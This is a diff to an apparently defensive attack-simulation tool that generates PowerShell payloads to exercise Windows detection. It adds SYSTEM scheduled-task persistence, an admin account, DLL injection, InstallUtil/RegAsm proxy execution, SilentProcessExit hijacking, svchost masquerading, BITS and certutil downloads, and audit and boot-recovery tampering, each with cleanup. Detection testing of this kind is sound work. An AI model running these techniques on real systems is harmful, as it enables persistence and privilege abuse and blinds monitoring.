@@ -29,6 +29,16 @@ import re
 
 DROP_DIR = r"C:\Users\Public\Downloads"
 
+# Kickstarter staging dir (kickstarter.py Stage-ExtraTools writes here). The staged
+# payloads below run a tool from this directory and fail loudly-but-honestly when it
+# is absent: "not staged" is a setup gap, not a detection.
+TOOLS_DIR = r"C:\ProgramData\LogSim"
+PSEXEC = TOOLS_DIR + r"\PsExec64.exe"
+NMAP = TOOLS_DIR + r"\nmap.exe"
+SEVENZR = TOOLS_DIR + r"\7zr.exe"
+PLINK = TOOLS_DIR + r"\plink.exe"
+WINPEAS = TOOLS_DIR + r"\winPEASx64.exe"
+
 _SAFE_TAG = re.compile(r"^[a-z0-9]{1,16}$")
 
 
@@ -1035,3 +1045,826 @@ ACTIVITY_PAYLOADS = {
         "execute": _wallpaper_deface_execute, "cleanup": _wallpaper_cleanup,
         "judge": _judge("wallpaper defacement"), "needs": ("tag",)},
 }
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# Tranche 2 -- detection-class coverage (no staged tools)
+#
+# These close the gaps the first live run exposed: the tenant alerts on scheduled
+# tasks, privileged-group changes, file reputation, BITS and signed-binary proxy
+# execution, and none of the original 25 payloads reached those detectors. Everything
+# here uses only Windows binaries; the only staged-tool dependency is tranche 3.
+# ══════════════════════════════════════════════════════════════════════════════
+
+def _wmic_process_create_execute(params):
+    tag = params["tag"]
+    bat, marker = _p(tag, "wmicproc.cmd"), _p(tag, "wmicproc.marker")
+    return (
+        _h() +
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$r = [ordered]@{ technique = 'wmic_process_create'; bat = $bat }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho wmicproc-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        # wmic.exe lives under System32\wbem, not System32 -- a bare Test-Path missed it.
+        "$wmic = 'C:\\Windows\\System32\\wbem\\wmic.exe'\n"
+        "if (-not (Test-Path $wmic)) { $wmic = 'wmic.exe' }\n"
+        "$r.wmic = $wmic\n"
+        # Win32_Process.Create needs an executable, not a .cmd -- wrap it in cmd.exe.
+        "try { & $wmic process call create ('cmd.exe /c \"' + $bat + '\"') 2>&1 | Out-Null; "
+        "$r.rc = $LASTEXITCODE; $r.executed = $true } "
+        "catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 4\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'WMIC Win32_Process.Create ran the child' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _wmic_process_create_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "wmicproc.cmd"),
+                                  _p(p["tag"], "wmicproc.marker")])(params)
+
+
+def _task_name(tag: str) -> str:
+    return f"logsim-{tag}"
+
+
+def _schtasks_persist_execute(params):
+    tag = params["tag"]
+    name = _task_name(tag)
+    bat, marker = _p(tag, "task.cmd"), _p(tag, "schtasks.marker")
+    return (
+        _h() +
+        "$name = " + _q(name) + "\n"
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$r = [ordered]@{ technique = 'schtasks_persist'; task = $name; bat = $bat }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho schtasks-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        "& schtasks.exe /delete /tn $name /f 2>&1 | Out-Null\n"
+        "try {\n"
+        "  & schtasks.exe /create /tn $name /tr $bat /sc onlogon /ru SYSTEM /rl HIGHEST /f 2>&1 | Out-Null\n"
+        "  $r.created = ($LASTEXITCODE -eq 0)\n"
+        "} catch { $r.created = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.created) {\n"
+        "  & schtasks.exe /run /tn $name 2>&1 | Out-Null\n"
+        "  $r.ran = ($LASTEXITCODE -eq 0)\n"
+        "}\n"
+        "Start-Sleep -Seconds 6\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.created) { $r.result = 'scheduled task registered (onlogon, SYSTEM) and run' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _schtasks_persist_cleanup(params):
+    tag = params["tag"]
+    name = _task_name(tag)
+    files = ",".join(_q(f) for f in (_p(tag, "task.cmd"), _p(tag, "schtasks.marker")))
+    return (
+        "& schtasks.exe /delete /tn " + _q(name) + " /f 2>&1 | Out-Null\n"
+        "foreach ($p in @(" + files + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = -not [bool](& schtasks.exe /query /tn " + _q(name) + " 2>&1 | Select-String 'logsim-') } "
+        "| ConvertTo-Json -Compress\n"
+    )
+
+
+def _account_name(tag: str) -> str:
+    return f"logsim{tag}"
+
+
+def _local_account_add_execute(params):
+    tag = params["tag"]
+    user = _account_name(tag)
+    pw = f"Lg!s{tag}9Q"
+    return (
+        _h() +
+        "$user = " + _q(user) + "\n"
+        "$pw = " + _q(pw) + "\n"
+        "$r = [ordered]@{ technique = 'local_account_add'; user = $user }\n"
+        "& net.exe user $user /delete 2>&1 | Out-Null\n"
+        "try {\n"
+        "  & net.exe user $user $pw /add 2>&1 | Out-Null\n"
+        "  $r.created = ($LASTEXITCODE -eq 0)\n"
+        "} catch { $r.created = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.created) {\n"
+        "  & net.exe localgroup administrators $user /add 2>&1 | Out-Null\n"
+        "  $r.admin_added = ($LASTEXITCODE -eq 0)\n"
+        "}\n"
+        "if ($r.created) { $r.result = 'local user created and added to Administrators' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _local_account_add_cleanup(params):
+    user = _account_name(params["tag"])
+    return (
+        "$user = " + _q(user) + "\n"
+        "& net.exe localgroup administrators $user /delete 2>&1 | Out-Null\n"
+        "& net.exe user $user /delete 2>&1 | Out-Null\n"
+        "& net.exe user $user 2>&1 | Out-Null\n"
+        "@{ removed = ($LASTEXITCODE -ne 0) } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _mavinject_inject_execute(params):
+    tag = params["tag"]
+    pidfile = _p(tag, "mavinject.pid")
+    return (
+        _h() +
+        "$r = [ordered]@{ technique = 'mavinject_inject' }\n"
+        "$mv = 'C:\\Windows\\System32\\mavinject.exe'\n"
+        "$dll = 'C:\\Windows\\System32\\version.dll'\n"
+        "$r.mavinject_present = Test-Path $mv\n"
+        "if (-not $r.mavinject_present) { $r.exec_error = 'mavinject.exe not present'; "
+        "$r | ConvertTo-Json -Compress; return }\n"
+        "try {\n"
+        "  $np = Start-Process -FilePath 'notepad.exe' -PassThru -WindowStyle Hidden -ErrorAction Stop\n"
+        "  Set-Content -Path " + _q(pidfile) + " -Value $np.Id -Encoding ASCII\n"
+        "  Start-Sleep -Seconds 2\n"
+        "  $r.target_pid = $np.Id\n"
+        "  & $mv ([string]$np.Id) /INJECTRUNNING $dll 2>&1 | Out-Null\n"
+        "  $r.rc = $LASTEXITCODE\n"
+        "  $r.injected = ($r.rc -eq 0)\n"
+        "  $r.process_alive = -not $np.HasExited\n"
+        "  try { Stop-Process -Id $np.Id -Force -ErrorAction SilentlyContinue } catch {}\n"
+        "} catch { $r.injected = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.injected) { $r.result = 'Mavinject injected version.dll into notepad' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _mavinject_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "mavinject.pid")])(params)
+
+
+_INSTALLUTIL_CS = """
+using System;
+using System.Collections;
+using System.ComponentModel;
+using System.Configuration.Install;
+[RunInstaller(true)]
+public class LogSimInstaller : Installer {
+  public override void Install(IDictionary state) {
+    System.IO.File.WriteAllText(@"__MARKER__", "installutil-__TAG__");
+    base.Install(state);
+  }
+  public override void Uninstall(IDictionary state) { base.Uninstall(state); }
+}
+"""
+
+
+def _installutil_proxy_execute(params):
+    tag = params["tag"]
+    src, exe, marker = (_p(tag, "installutil.cs"), _p(tag, "installutil.exe"),
+                        _p(tag, "installutil.marker"))
+    source = _INSTALLUTIL_CS.replace("__MARKER__", marker).replace("__TAG__", tag)
+    return (
+        _h() +
+        "$src = " + _q(src) + "\n"
+        "$exe = " + _q(exe) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$r = [ordered]@{ technique = 'installutil_proxy'; source = $src; exe = $exe }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $src) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "Set-Content -Path $src -Value " + _q(source) + " -Encoding ASCII\n"
+        "$fw = 'C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319'\n"
+        "if (-not (Test-Path (Join-Path $fw 'csc.exe'))) { $fw = 'C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319' }\n"
+        "$csc = Join-Path $fw 'csc.exe'\n"
+        "$iu = Join-Path $fw 'InstallUtil.exe'\n"
+        "$r.compiler = $csc\n"
+        "if ((Test-Path $csc) -and (Test-Path $iu)) {\n"
+        "  try {\n"
+        "    $sci = Join-Path $fw 'System.Configuration.Install.dll'\n"
+        "    & $csc /nologo /target:exe ('/out:' + $exe) ('/r:' + $sci) $src 2>&1 | Out-Null\n"
+        "    $r.compiled = ((Test-Path $exe) -and ($LASTEXITCODE -eq 0))\n"
+        "  } catch { $r.compiled = $false; $r.exec_error = $_.Exception.Message }\n"
+        "  if ($r.compiled) {\n"
+        "    try { & $iu /logfile= /LogToConsole=false $exe 2>&1 | Out-Null; "
+        "$r.installutil_rc = $LASTEXITCODE; $r.executed = $true } "
+        "catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "  }\n"
+        "} else { $r.compiled = $false; $r.exec_error = 'csc.exe/InstallUtil.exe not found under .NET Framework v4' }\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'InstallUtil ran the assembly Install method' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _installutil_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "installutil.cs"),
+                                  _p(p["tag"], "installutil.exe"),
+                                  _p(p["tag"], "installutil.pdb"),
+                                  _p(p["tag"], "installutil.marker")])(params)
+
+
+_REGASM_CS = """
+using System;
+using System.Runtime.InteropServices;
+[ComVisible(true)]
+[Guid("__GUID__")]
+[ProgId("LogSim.__TAG__")]
+[ClassInterface(ClassInterfaceType.None)]
+public class LogSimCom {
+  [ComRegisterFunction]
+  public static void Register(Type t) {
+    System.IO.File.WriteAllText(@"__MARKER__", "regasm-__TAG__");
+  }
+  [ComUnregisterFunction]
+  public static void Unregister(Type t) { }
+}
+"""
+
+
+def _regasm_proxy_execute(params):
+    tag = params["tag"]
+    guid = _guid(tag, "regasm")
+    src, dll, marker = (_p(tag, "regasm.cs"), _p(tag, "regasm.dll"),
+                        _p(tag, "regasm.marker"))
+    source = (_REGASM_CS.replace("__MARKER__", marker).replace("__TAG__", tag)
+              .replace("__GUID__", guid))
+    return (
+        _h() +
+        "$src = " + _q(src) + "\n"
+        "$dll = " + _q(dll) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$guid = " + _q(guid) + "\n"
+        "$r = [ordered]@{ technique = 'regasm_proxy'; source = $src; dll = $dll; clsid = $guid }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $src) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "Set-Content -Path $src -Value " + _q(source) + " -Encoding ASCII\n"
+        "$fw = 'C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319'\n"
+        "if (-not (Test-Path (Join-Path $fw 'csc.exe'))) { $fw = 'C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319' }\n"
+        "$csc = Join-Path $fw 'csc.exe'\n"
+        "$regasm = Join-Path $fw 'RegAsm.exe'\n"
+        "$r.tool = $regasm\n"
+        "if ((Test-Path $csc) -and (Test-Path $regasm)) {\n"
+        "  try {\n"
+        "    & $csc /nologo /target:library ('/out:' + $dll) $src 2>&1 | Out-Null\n"
+        "    $r.compiled = ((Test-Path $dll) -and ($LASTEXITCODE -eq 0))\n"
+        "  } catch { $r.compiled = $false; $r.exec_error = $_.Exception.Message }\n"
+        "  if ($r.compiled) {\n"
+        "    try { & $regasm /nologo $dll 2>&1 | Out-Null; "
+        "$r.regasm_rc = $LASTEXITCODE; $r.executed = $true } "
+        "catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "  }\n"
+        "} else { $r.compiled = $false; $r.exec_error = 'csc.exe/RegAsm.exe not found under .NET Framework v4' }\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'RegAsm invoked the ComRegisterFunction' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _regasm_cleanup(params):
+    tag = params["tag"]
+    guid = _guid(tag, "regasm")
+    keys = [("Registry::HKEY_CLASSES_ROOT\\CLSID\\" + guid),
+            ("Registry::HKEY_CLASSES_ROOT\\LogSim." + tag)]
+    files = [_p(tag, "regasm.cs"), _p(tag, "regasm.dll"), _p(tag, "regasm.marker")]
+    return (
+        "$dll = " + _q(_p(tag, "regasm.dll")) + "\n"
+        "$fw = 'C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319'\n"
+        "if (-not (Test-Path (Join-Path $fw 'RegAsm.exe'))) { $fw = 'C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319' }\n"
+        "$regasm = Join-Path $fw 'RegAsm.exe'\n"
+        "if ((Test-Path $dll) -and (Test-Path $regasm)) { & $regasm /u $dll 2>&1 | Out-Null }\n"
+        "foreach ($k in @(" + ",".join(_q(k) for k in keys) + ")) { if (Test-Path $k) { "
+        "Remove-Item -Path $k -Recurse -Force -ErrorAction SilentlyContinue } }\n"
+        "foreach ($p in @(" + ",".join(_q(f) for f in files) + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _silent_process_exit_execute(params):
+    tag = params["tag"]
+    key = _ifeo_key("notepad.exe")
+    sub = key + "\\SilentProcessExit"
+    bat, marker = _p(tag, "silentexit.cmd"), _p(tag, "silentexit.marker")
+    prev = _p(tag, "silentexit.prev")
+    return (
+        _h() +
+        "$key = " + _q(key) + "\n"
+        "$sub = " + _q(sub) + "\n"
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$prevfile = " + _q(prev) + "\n"
+        "$r = [ordered]@{ technique = 'silent_process_exit'; key = $sub }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho silentexit-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        "try {\n"
+        "  $old = (Get-ItemProperty -Path $key -Name GlobalFlag -ErrorAction SilentlyContinue).GlobalFlag\n"
+        "  if ($null -ne $old) { Set-Content -Path $prevfile -Value $old -Encoding ASCII }\n"
+        "  New-Item -Path $sub -Force | Out-Null\n"
+        "  Set-ItemProperty -Path $sub -Name MonitorProcess -Value ('cmd.exe /c ' + $bat)\n"
+        "  Set-ItemProperty -Path $key -Name GlobalFlag -Value 0x200 -Type DWord\n"
+        "  $r.key_set = $true\n"
+        "} catch { $r.key_set = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.key_set) {\n"
+        "  $np = Start-Process -FilePath 'notepad.exe' -PassThru -WindowStyle Hidden -ErrorAction SilentlyContinue\n"
+        "  Start-Sleep -Seconds 3\n"
+        "  if ($np -and -not $np.HasExited) { Stop-Process -Id $np.Id -Force -ErrorAction SilentlyContinue }\n"
+        "}\n"
+        "Start-Sleep -Seconds 5\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'SilentProcessExit monitor ran when notepad exited' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _silent_process_exit_cleanup(params):
+    tag = params["tag"]
+    key = _ifeo_key("notepad.exe")
+    sub = key + "\\SilentProcessExit"
+    prev = _p(tag, "silentexit.prev")
+    files = ",".join(_q(f) for f in (_p(tag, "silentexit.cmd"),
+                                     _p(tag, "silentexit.marker")))
+    return (
+        "$key = " + _q(key) + "\n"
+        "$sub = " + _q(sub) + "\n"
+        "$prevfile = " + _q(prev) + "\n"
+        "if (Test-Path $sub) { Remove-Item -Path $sub -Recurse -Force -ErrorAction SilentlyContinue }\n"
+        "if (Test-Path $key) {\n"
+        "  if (Test-Path $prevfile) {\n"
+        "    $v = [int](Get-Content $prevfile -ErrorAction SilentlyContinue)\n"
+        "    Set-ItemProperty -Path $key -Name GlobalFlag -Value $v -Type DWord\n"
+        "  } else { Remove-ItemProperty -Path $key -Name GlobalFlag -ErrorAction SilentlyContinue }\n"
+        "  $names = @((Get-Item $key).GetValueNames())\n"
+        "  $subs = @(Get-ChildItem $key -ErrorAction SilentlyContinue)\n"
+        "  if ($names.Count -eq 0 -and $subs.Count -eq 0) { Remove-Item -Path $key -Force -ErrorAction SilentlyContinue }\n"
+        "}\n"
+        "foreach ($p in @(" + files + "," + _q(prev) + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _masquerade_copy_execute(params):
+    tag = params["tag"]
+    exe, bat, marker = (_p(tag, "svchost.exe"), _p(tag, "masquerade.cmd"),
+                        _p(tag, "masquerade.marker"))
+    return (
+        _h() +
+        "$exe = " + _q(exe) + "\n"
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$r = [ordered]@{ technique = 'masquerade_copy'; exe = $exe }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $exe) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho masquerade-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        "try { Copy-Item -Path 'C:\\Windows\\System32\\cmd.exe' -Destination $exe -Force -ErrorAction Stop; "
+        "$r.copied = (Test-Path $exe) } catch { $r.copied = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.copied) {\n"
+        "  try { & $exe /c $bat 2>&1 | Out-Null; $r.rc = $LASTEXITCODE; $r.executed = $true } "
+        "catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "}\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'cmd.exe copy named svchost.exe ran the child' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _masquerade_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "svchost.exe"),
+                                  _p(p["tag"], "masquerade.cmd"),
+                                  _p(p["tag"], "masquerade.marker")])(params)
+
+
+def _bits_job_execute(params):
+    tag = params["tag"]
+    job = f"logsim-{tag}"
+    bat, marker = _p(tag, "bits.cmd"), _p(tag, "bits.marker")
+    dst = _p(tag, "bits-dst.txt")
+    return (
+        _h() +
+        "$job = " + _q(job) + "\n"
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$dst = " + _q(dst) + "\n"
+        "$r = [ordered]@{ technique = 'bits_job'; job = $job }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho bits-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        "& bitsadmin.exe /cancel $job 2>&1 | Out-Null\n"
+        "try {\n"
+        "  & bitsadmin.exe /create $job 2>&1 | Out-Null\n"
+        "  $r.created = ($LASTEXITCODE -eq 0)\n"
+        "  if ($r.created) {\n"
+        "    & bitsadmin.exe /addfile $job 'http://127.0.0.1:1/logsim.txt' $dst 2>&1 | Out-Null\n"
+        "    & bitsadmin.exe /setnotifycmdline $job 'cmd.exe' ('/c ' + $bat) 2>&1 | Out-Null\n"
+        "    $r.notify_set = ($LASTEXITCODE -eq 0)\n"
+        "    & bitsadmin.exe /resume $job 2>&1 | Out-Null\n"
+        "    Start-Sleep -Seconds 8\n"
+        "    & bitsadmin.exe /complete $job 2>&1 | Out-Null\n"
+        "  }\n"
+        "} catch { $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 3\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "& bitsadmin.exe /cancel $job 2>&1 | Out-Null\n"
+        "if ($r.created) { $r.result = 'BITS job created with a notify command, then cancelled' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _bits_cleanup(params):
+    tag = params["tag"]
+    return (
+        "& bitsadmin.exe /cancel " + _q(f"logsim-{tag}") + " 2>&1 | Out-Null\n"
+        + _rm_cleanup(lambda p: [_p(p["tag"], "bits.cmd"),
+                                 _p(p["tag"], "bits.marker"),
+                                 _p(p["tag"], "bits-dst.txt")])(params)
+    )
+
+
+# The canonical EICAR test string: every AV/file-reputation engine flags it and it is
+# inert by design. Written, never executed -- the write is what the agent evaluates.
+EICAR_TEST_STRING = (
+    r"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+)
+
+
+def _eicar_drop_execute(params):
+    tag = params["tag"]
+    f = _p(tag, "eicar.com")
+    return (
+        _h() +
+        "$f = " + _q(f) + "\n"
+        "$eicar = " + _q(EICAR_TEST_STRING) + "\n"
+        "$r = [ordered]@{ technique = 'eicar_drop'; file = $f }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $f) | Out-Null\n"
+        # One EICAR carrier at a time: clear earlier runs' files first.
+        "Get-ChildItem -Path (Split-Path $f) -Filter 'logsim-*-eicar.com' -ErrorAction SilentlyContinue | "
+        "Remove-Item -Force -ErrorAction SilentlyContinue\n"
+        "try { [IO.File]::WriteAllText($f, $eicar); $r.written = $true } "
+        "catch { $r.written = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 5\n"
+        "$r.present = Test-Path $f\n"
+        "if ($r.present) {\n"
+        "  $r.bytes = (Get-Item $f).Length\n"
+        "  try { $r.sha256 = (Get-FileHash -Path $f -Algorithm SHA256).Hash.ToLower() } catch {}\n"
+        "}\n"
+        "if ($r.present) { $r.result = 'EICAR test file on disk (inert; left for agent analysis)' }\n"
+        "else { $r.result = 'EICAR test file was removed on write (agent/AV quarantine)' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _eicar_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "eicar.com")])(params)
+
+
+def _certutil_urlcache_execute(params):
+    tag = params["tag"]
+    out = _p(tag, "urlcache.txt")
+    url = "http://example.com/"
+    return (
+        _h() +
+        "$out = " + _q(out) + "\n"
+        "$url = " + _q(url) + "\n"
+        "$r = [ordered]@{ technique = 'certutil_urlcache'; url = $url; out = $out }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $out) | Out-Null\n"
+        "if (Test-Path $out) { Remove-Item -Force $out -ErrorAction SilentlyContinue }\n"
+        "try {\n"
+        "  $p = Start-Process -FilePath 'certutil.exe' -ArgumentList '-urlcache','-f',$url,$out "
+        "-PassThru -WindowStyle Hidden -ErrorAction Stop\n"
+        "  $r.started = $true\n"
+        "  try { Wait-Process -Id $p.Id -Timeout 20 -ErrorAction Stop } "
+        "catch { if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue } }\n"
+        "} catch { $r.started = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.downloaded = Test-Path $out\n"
+        "if ($r.downloaded) { $r.bytes = (Get-Item $out).Length }\n"
+        "if ($r.started) { $r.result = 'certutil -urlcache -f download attempted' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _urlcache_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "urlcache.txt")])(params)
+
+
+def _pktmon_capture_execute(params):
+    tag = params["tag"]
+    etl = _p(tag, "capture.etl")
+    return (
+        _h() +
+        "$etl = " + _q(etl) + "\n"
+        "$r = [ordered]@{ technique = 'pktmon_capture'; etl = $etl }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $etl) | Out-Null\n"
+        "& pktmon.exe filter add LogSim -p 445 -t tcp 2>&1 | Out-Null\n"
+        "& pktmon.exe start --capture --pkt-size 64 --file-name $etl 2>&1 | Out-Null\n"
+        "$r.started = ($LASTEXITCODE -eq 0)\n"
+        "Start-Sleep -Seconds 6\n"
+        "& pktmon.exe stop 2>&1 | Out-Null\n"
+        "$r.stopped = ($LASTEXITCODE -eq 0)\n"
+        "& pktmon.exe filter remove 2>&1 | Out-Null\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.capture_created = Test-Path $etl\n"
+        "if ($r.capture_created) { $r.bytes = (Get-Item $etl).Length }\n"
+        "if ($r.started) { $r.result = 'pktmon packet capture started and stopped' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _pktmon_cleanup(params):
+    return (
+        "& pktmon.exe stop 2>&1 | Out-Null\n"
+        "& pktmon.exe filter remove 2>&1 | Out-Null\n"
+        + _rm_cleanup(lambda p: [_p(p["tag"], "capture.etl")])(params)
+    )
+
+
+def _bcdedit_recovery_execute(params):
+    return (
+        _h() +
+        "$r = [ordered]@{ technique = 'bcdedit_recovery' }\n"
+        "try { & bcdedit.exe /set '{default}' recoveryenabled No 2>&1 | Out-Null; "
+        "$r.disabled = ($LASTEXITCODE -eq 0) } "
+        "catch { $r.disabled = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 2\n"
+        "try { & bcdedit.exe /set '{default}' recoveryenabled Yes 2>&1 | Out-Null; "
+        "$r.reverted = ($LASTEXITCODE -eq 0) } catch { $r.reverted = $false }\n"
+        "$enum = (& bcdedit.exe /enum '{current}' 2>&1 | Out-String)\n"
+        "$r.recovery_enabled = ($enum -match 'recoveryenabled\\s+Yes')\n"
+        "if (-not $r.recovery_enabled) { $r.exec_error = 'recoveryenabled did not read back Yes -- check bcdedit manually' }\n"
+        "if ($r.disabled) { $r.result = 'recovery disabled then re-enabled' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _auditpol_disable_execute(params):
+    return (
+        _h() +
+        "$r = [ordered]@{ technique = 'auditpol_disable'; subcategory = 'Logon' }\n"
+        "try { & auditpol.exe /set /subcategory:'Logon' /success:disable /failure:disable 2>&1 | Out-Null; "
+        "$r.disabled = ($LASTEXITCODE -eq 0) } "
+        "catch { $r.disabled = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 2\n"
+        "try { & auditpol.exe /set /subcategory:'Logon' /success:enable /failure:enable 2>&1 | Out-Null; "
+        "$r.reverted = ($LASTEXITCODE -eq 0) } catch { $r.reverted = $false }\n"
+        "$r.setting = ((& auditpol.exe /get /subcategory:'Logon' 2>&1 | Out-String).Trim())\n"
+        "if (-not $r.reverted) { $r.exec_error = 'Logon auditing may be left disabled -- re-enable it manually' }\n"
+        "if ($r.disabled) { $r.result = 'Logon audit policy disabled then restored' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# Tranche 3 -- staged hacktools (Kickstarter Stage-ExtraTools)
+#
+# The download/write of a known hacktool is itself a detection class this tenant has
+# never exercised, and running it adds the execution-side verdict. Every payload
+# reports `missing` (and judges False) when the tool was not staged, so "not staged"
+# is never mistaken for "the detector missed it".
+# ══════════════════════════════════════════════════════════════════════════════
+
+def _tool_guard(tool_path: str) -> str:
+    """Missing-tool early exit shared by the staged payloads (prints one JSON line)."""
+    return (
+        "$exe = " + _q(tool_path) + "\n"
+        "if (-not (Test-Path $exe)) { @{ tool = (Split-Path $exe -Leaf); missing = $true } "
+        "| ConvertTo-Json -Compress; return }\n"
+    )
+
+
+def _tool_judge(label: str, tool: str):
+    def judge(rc, out):
+        if not out:
+            return False, f"no result from payload (rc={rc})"
+        if out.get("missing"):
+            return False, (f"{tool} not staged on the box -- run the Kickstarter "
+                           "(Stage-ExtraTools) or copy it to " + TOOLS_DIR)
+        if out.get("exec_error") and not out.get("result"):
+            return True, f"{label} attempted — {str(out['exec_error'])[:100]}"
+        return True, f"{label}: {out.get('result') or 'executed'}"
+    return judge
+
+
+def _psexec_local_execute(params):
+    tag = params["tag"]
+    bat, marker = _p(tag, "psexec.cmd"), _p(tag, "psexec.marker")
+    return (
+        _h() +
+        _tool_guard(PSEXEC) +
